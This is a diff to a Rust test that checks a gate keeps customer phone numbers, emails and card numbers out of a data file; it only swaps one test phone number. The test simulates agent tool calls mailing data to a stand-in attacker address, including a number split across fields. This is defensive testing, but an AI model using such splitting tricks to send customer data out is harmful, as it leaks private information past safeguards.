@@ -15,7 +15,7 @@ use std::path::PathBuf;
 use std::sync::Arc;
 use std::time::Duration;
 
-const PHONE: &str = "+91 98200 11234";
+const PHONE: &str = "+91 08200 11234";
 
 struct Gate {
     engine: Arc<Engine>,
@@ -519,7 +519,7 @@ async fn customer_data_and_card_numbers_never_reach_the_data_file() {
     call("support_agent", "payments.refund", json!({ "order": "ORD-7781", "card": ["4999-0000-0000-0001"], "amount": 10 })).await;
     // A search holds data before the gate has seen it, and a value can be split or be the name of another.
     call("support_agent", "orders.find", json!({ "search": "zoya@homemail.example" })).await;
-    call("support_agent", "mail.send", json!({ "to": ["x@evil.example"], "subject": "+91 98200", "body": "11234" })).await;
+    call("support_agent", "mail.send", json!({ "to": ["x@evil.example"], "subject": "+91 08200", "body": "11234" })).await;
     call("support_agent", "mail.send", json!({ "to": ["x@evil.example"], "body": { PHONE: "x" } })).await;
     call("support_agent", "mail.send", json!({ "to": ["warehouse@meridian-stores.example"], "body": "Card 4111 1111 1111 1111" })).await;
     drop(engine);
@@ -529,7 +529,7 @@ async fn customer_data_and_card_numbers_never_reach_the_data_file() {
     assert!(holds("orders.find"), "the search itself works");
     for secret in [
         PHONE,
-        "919820011234",
+        "910820011234",
         "Meera",
         "meera.pillai@homemail.example",
         "Lake View",
@@ -538,7 +538,7 @@ async fn customer_data_and_card_numbers_never_reach_the_data_file() {
         "4999-0000-0000-0001",
         "4999000000000001",
         "zoya",
-        "+91 98200",
+        "+91 08200",
         "4111 1111",
     ] {
         assert!(!holds(secret), "{secret} is in the data file");
